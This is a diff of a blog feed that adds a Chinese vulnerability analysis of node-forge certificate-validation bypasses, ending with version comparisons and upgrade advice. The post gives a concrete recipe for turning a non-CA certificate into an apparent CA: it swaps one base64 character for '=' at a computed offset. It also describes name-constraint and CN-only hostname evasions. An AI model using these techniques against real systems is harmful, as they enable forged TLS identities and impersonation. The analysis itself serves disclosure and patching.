class="number">4</span>) | (enc3 &gt;&gt; <span class="number">2</span>));</span><br><span class="line">  <span class="keyword">if</span> (enc4 !== <span class="number">64</span>) &#123;</span><br><span class="line">    output += <span class="built_in">String</span>.fromCharCode(((enc3 &amp; <span class="number">3</span>) &lt;&lt; <span class="number">6</span>) | enc4);</span><br><span class="line">  &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>=</code>  在表里的值是 64。如果  <code>=</code>  落在某一组的第一个字符位置， <code>enc1 &lt;&lt; 2</code>  等于 256， <code>String.fromCharCode</code>  得到的是一个码位 256 到 259 的字符，而不是一个字节。后面两个字符位置因为  <code>enc3 !== 64</code>  的判断还会照常解码，只是第一字节被换掉了：原来  <code>enc1 = 0</code>  时这一字节是  <code>enc2 &gt;&gt; 4</code> ，现在变成了  <code>0x100 | (enc2 &gt;&gt; 4)</code> 。1.4.6 给这一行加了  <code>&amp; 0xFF</code> 。</p>
+<p>这个高于 0xFF 的字符码，在两个地方被区别对待。ASN.1 解析读  <code>basicConstraints</code>  的 cA 时比的是  <code>value.charCodeAt(0) !== 0x00</code> ，字符码 256 显然不等于 0，于是 cA 成了 true；而做签名校验前算 SHA-256 时， <code>forge.util.createBuffer().putBytes()</code>  只取  <code>charCodeAt(i) &amp; 0xFF</code> ，高出的那一位被抹掉，哈希和原证书一模一样，验签照样通过。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798583171619-s2kkp-img-1798583171619.png?v=2" alt="两条读取路径：扩展解析读到 256，签名校验只取低 8 位" /></p>
+<p>要让它生效，0x00 这个字节的落点得满足两个对齐条件：一是它在 DER 里的下标要能被 3 整除，这样它正好是 base64 一组四个字符的起始字节，改的就是那组的第一个字符；二是它在 TBS 里的位置要能被 4 整除，落在 SHA-256 的 32 位字里不产生错位。中间证书里显式写  <code>basicConstraints cA=false</code>  的 DER 是  <code>30 03 01 01 00</code> ，末尾那个 00 就是可以改的目标，靠调 serial 的长度把它挪到合适的位置。实测 serial 取  <code>01</code>  加上 8 组  <code>ab</code> （共 9 字节）时，这个 00 落在整份 DER 的第 444 个字节、TBS 的第 440 个字节，两个条件都满足，把该组 base64 的第一个字符  <code>A</code>  换成  <code>=</code>  即可：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">序列号        01 ab ab ab ab ab ab ab ab</span><br><span class="line">0x00 下标     444 (DER) / 440 (TBS)</span><br><span class="line">base64[i]     A → =</span><br></pre></td></tr></table></figure>
+<p>1.4.5 解析后  <code>charCodeAt(444)</code>  是 256， <code>getExtension('basicConstraints').cA</code>  为 true， <code>root.verify()</code>  为 true，再拿这张 &quot;CA&quot; 去签一张  <code>owned.example</code>  的 leaf， <code>verifyCertificateChain()</code>  能过；1.4.6 同一个字节读回来是 0，cA 是 false，链校验报  <code>Certificate basicConstraints indicates the certificate is not a CA.</code> 。</p>
+<p>这条只影响用 PEM 加载证书的路径： <code>pki.certificateFromPem()</code> 、从 PEM 文件读出来的 caStore。TLS 握手里传的是 DER 字节，不会经过 base64 解码，所以  <code>forge.tls</code>  的线上路径用不上；但把证书存在磁盘、配置、接口返回里再读进内存的应用都要过这一段。</p>
+<h2 id="145-还补了四个边角"><a class="anchor" href="#145-还补了四个边角">#</a> 1.4.5 还补了四个边角</h2>
+<ul>
+<li><strong>末尾的点</strong>：被排除子树是  <code>evil.com</code> ，leaf 的 dNSName 写成  <code>evil.com.</code> 。1.4.3 和 1.4.4 按字面比，不匹配，链通过；1.4.5 和 1.4.6 去掉尾点再比，报 excluded by a name constraint。</li>
+<li><strong>通配 dNSName</strong>：被排除  <code>a.example.com</code> ，leaf 写  <code>*.example.com</code> 。主机名校验（比如 Node.js 的 checkServerIdentity）会把  <code>*.example.com</code>  认给  <code>a.example.com</code> ，但 1.4.3 和 1.4.4 只按字符串比，链通过；1.4.5 和 1.4.6 拒绝。</li>
+<li><strong>directoryName 的字符串类型</strong>：被排除子树用 UTF8String 写  <code>O=Evil</code> ，leaf 的 subject 用 UniversalString（tag 28）写同样的  <code>Evil</code> 。1.4.3 和 1.4.4 按原始字节比，对不上，链通过；1.4.5 和 1.4.6 先按类型解码再比，报 excluded。</li>
+<li><strong>URI 里的反斜杠</strong>：被排除 URI 是  <code>evil.com</code> ，leaf 的 SAN URI 写  <code>http://evil.com\@good.com/</code> 。WHATWG 的 URL 解析把反斜杠当斜杠， <code>new URL(...).hostname</code>  得到  <code>evil.com</code> ；1.4.3 和 1.4.4 的约束检查读到的却是  <code>good.com</code> ，不匹配，链通过；1.4.5 和 1.4.6 直接把这个 URI 当成没法比较的名字，报  <code>Certificate name constraint of type uniformResourceIdentifier is not supported.</code> 。</li>
+</ul>
+<h2 id="forgehttp-只看-cncve-2026-159117"><a class="anchor" href="#forgehttp-只看-cncve-2026-159117">#</a> forge.http 只看 CN（CVE-2026-159117）</h2>
+<p>链还是那套：root 签一个 permitted 为  <code>x.attacker.example</code>  的中间 CA，中间 CA 签一张 CN 为  <code>victim.example</code> 、SAN 只有  <code>x.attacker.example</code>  的 leaf。这张 leaf 的 SAN 在约束内，链校验本来就过。</p>
+<p>问题出在  <code>forge.http</code>  默认的 verify 回调，也就是 README 里给  <code>forge.tls</code>  客户端示例写的那段 CN 检查：只拿  <code>certs[0].subject.getField('CN').value</code>  去比  <code>virtualHost</code> 。用它去连  <code>victim.example</code> ，1.4.6 的握手照样 connected。1.5.0 把 http.js 换成了  <code>_matchesHost()</code> ，先比 subjectAltName 里的 dNSName 并支持通配，没有 dNSName 才看 CN；同一张 leaf， <code>_matchesHost(leaf, 'victim.example')</code>  返回 false， <code>_matchesHost(leaf, 'x.attacker.example')</code>  返回 true。</p>
+<h2 id="版本对照"><a class="anchor" href="#版本对照">#</a> 版本对照</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798581145580-59wh4-fig2_before_after.png" alt="1.4.5 前后校验逻辑对照" /></p>
+<table>
+<thead>
+<tr>
+<th>用例</th>
+<th>1.4.3</th>
+<th>1.4.4</th>
+<th>1.4.5</th>
+<th>1.4.6</th>
+<th>1.5.0</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>161318 废弃 SAN OID</td>
+<td>通过</td>
+<td>通过</td>
+<td>拒绝</td>
+<td>拒绝</td>
+<td>未测</td>
+</tr>
+<tr>
+<td>161319 锚约束 + self-issued</td>
+<td>通过</td>
+<td>通过</td>
+<td>拒绝</td>
+<td>拒绝</td>
+<td>未测</td>
+</tr>
+<tr>
+<td>161320 重复 basicConstraints</td>
+<td>通过</td>
+<td>通过</td>
+<td>拒绝</td>
+<td>拒绝</td>
+<td>未测</td>
+</tr>
+<tr>
+<td>161164 错位等号</td>
+<td>通过</td>
+<td>通过</td>
+<td>通过</td>
+<td>拒绝</td>
+<td>未测</td>
+</tr>
+<tr>
+<td>trailing dot</td>
+<td>通过</td>
+<td>通过</td>
+<td>拒绝</td>
+<td>拒绝</td>
+<td>未测</td>
+</tr>
+<tr>
+<td>wildcard dNSName</td>
+<td>通过</td>
+<td>通过</td>
+<td>拒绝</td>
+<td>拒绝</td>
+<td>未测</td>
+</tr>
+<tr>
+<td>directoryName UniversalString</td>
+<td>通过</td>
+<td>通过</td>
+<td>拒绝</td>
+<td>拒绝</td>
+<td>未测</td>
+</tr>
+<tr>
+<td>URI 反斜杠</td>
+<td>通过</td>
+<td>通过</td>
+<td>拒绝</td>
+<td>拒绝</td>
+<td>未测</td>
+</tr>
+<tr>
+<td>159117 forge.http CN-only</td>
+<td>未测</td>
+<td>未测</td>
+<td>未测</td>
+<td>通过</td>
+<td>拒绝</td>
+</tr>
+</tbody>
+</table>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798581150275-oqh2v-fig3_results.png" alt="四个版本上的实测结果" /></p>
+<h2 id="升级和自查"><a class="anchor" href="#升级和自查">#</a> 升级和自查</h2>
+<p>npm 上 node-forge 现在最新是 1.6.0，1.5.0 起上面这些复现全部不再通过。还在用 1.4.x 的，至少升到 1.5.0；只做证书链校验、不碰 http 模块的，1.4.6 也把前四条连同 1.4.6 修的 directoryName 按 RDN 比较一起补了。</p>
+<p>另外两点从这次复测里能直接看出来：应用自己写 verify 回调判断主机名时，要按 RFC 6125 先比 subjectAltName 里的 dNSName，没有 dNSName 才退回 CN，README 老示例里的 CN-only 写法就是 159117 的源头；按名字取扩展的代码（ <code>getExtension('subjectAltName')</code> ）在 1.4.6 之前可能拿到废弃 OID 那份，改成按 OID  <code>2.5.29.17</code>  取就不会有歧义。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>node-forge</tag>
+        <tag>X.509</tag>
+        <tag>证书校验</tag>
+        <tag>CVE-2026-161164</tag>
+        <tag>JavaScript</tag>
       </tags>
   </entry>
   <entry>
@@ -3553,9 +4017,9 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>RCE</tag>
         <tag>漏洞复现</tag>
+        <tag>漏洞分析</tag>
         <tag>沙箱逃逸</tag>
         <tag>Node.js</tag>
       </tags>
@@ -4777,8 +5241,8 @@
         <category>安全研究</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>漏洞复现</tag>
+        <tag>漏洞分析</tag>
         <tag>Samba</tag>
         <tag>CVE-2026-126983</tag>
       </tags>
@@ -5285,8 +5749,8 @@
         <category>安全研究</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>OpenSSL</tag>
+        <tag>漏洞分析</tag>
         <tag>wolfSSL</tag>
         <tag>X509_verify_cert</tag>
         <tag>证书链</tag>
